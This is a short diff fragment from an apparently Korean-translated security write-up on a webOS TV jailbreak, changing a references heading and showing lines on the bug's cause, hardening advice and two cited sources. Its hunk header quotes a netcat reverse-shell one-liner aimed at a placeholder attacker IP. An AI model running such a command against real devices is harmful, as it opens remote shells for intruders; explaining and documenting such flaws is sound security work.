@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - 이 유형의 bug는 권한이 없는 client state(TIDs)에서 파생된 값을 신뢰하고, 이를 권한이 있는 signal handler 또는 logic에 연결할 때 발생합니다.<sup>[[1]](#references)</sup>
 - socket에서 credentials를 강제하고, message format을 검증하며, 권한이 있는 작업을 외부에서 제공된 thread identifier와 분리하여 보안을 강화합니다.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>참고 자료
 
 - [1] [재미로 webOS Jailbreak하기 (그냥 재미로)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal, Authentication Bypass 및 Full Device Takeover (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
